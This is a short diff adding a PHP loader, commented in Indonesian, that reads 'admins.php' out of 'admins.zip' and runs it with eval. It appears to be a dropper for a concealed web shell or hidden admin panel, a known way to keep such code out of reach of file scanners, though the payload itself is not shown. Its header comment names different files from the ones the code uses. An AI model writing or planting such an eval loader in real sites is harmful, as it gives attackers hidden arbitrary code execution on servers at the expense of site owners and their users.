@@ -1,0 +1,29 @@
+<?php
+// loader.php - Load dan jalankan index.php dari dalam a.zip
+
+$zipFile = 'admins.zip';           // File ZIP
+$entryFile = 'admins.php';     // File PHP yang akan dijalankan
+
+// Validasi ZIP
+if (!file_exists($zipFile)) {
+    die("File ZIP tidak ditemukan!");
+}
+
+$zip = new ZipArchive;
+if ($zip->open($zipFile) !== TRUE) {
+    die("Gagal membuka ZIP!");
+}
+
+// Ambil isi file PHP dari ZIP
+$phpCode = $zip->getFromName($entryFile);
+
+if ($phpCode === false) {
+    $zip->close();
+    die("File '$entryFile' tidak ada di dalam ZIP!");
+}
+
+// Set working directory virtual (opsional)
+$zip->close();
+
+// Jalankan kode PHP
+eval('?>' . $phpCode);
